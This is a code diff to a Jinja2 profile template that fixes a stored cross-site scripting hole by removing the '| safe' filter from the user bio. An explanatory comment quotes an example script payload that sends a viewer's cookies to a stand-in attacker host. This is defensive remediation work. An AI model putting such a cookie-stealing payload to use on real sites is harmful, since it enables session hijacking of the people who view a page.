@@ -8,7 +8,21 @@
     <div class="profile-info">
         <p><strong>Email:</strong> {{ user.email }}</p>
         <p><strong>Role:</strong> {{ user.role }}</p>
-        <p><strong>Bio:</strong> {{ user.bio | safe }}</p>
+        {#
+          [H-05 FIX] Was `{{ user.bio | safe }}`. The `| safe` filter
+          disables Jinja2's autoescaping, so a bio of
+          `<script>fetch('//evil/'+document.cookie)</script>` ran in the
+          browser of anyone who viewed the profile. Since GET /profile/<id>
+          has no auth at all, the attacker could send the link to an admin
+          externally — no login required on the victim side.
+
+          Jinja2 autoescapes by default in HTML templates. Removing
+          `| safe` means `<` renders as `&lt;`, `>` as `&gt;`, etc. — the
+          bio displays as LITERAL TEXT. If rich formatting is ever wanted,
+          sanitize with bleach.clean() on WRITE (server-side, allowlist of
+          tags) and still render without `| safe`.
+        #}
+        <p><strong>Bio:</strong> {{ user.bio }}</p>
         <p><strong>Member since:</strong> {{ user.created_at }}</p>
     </div>
 
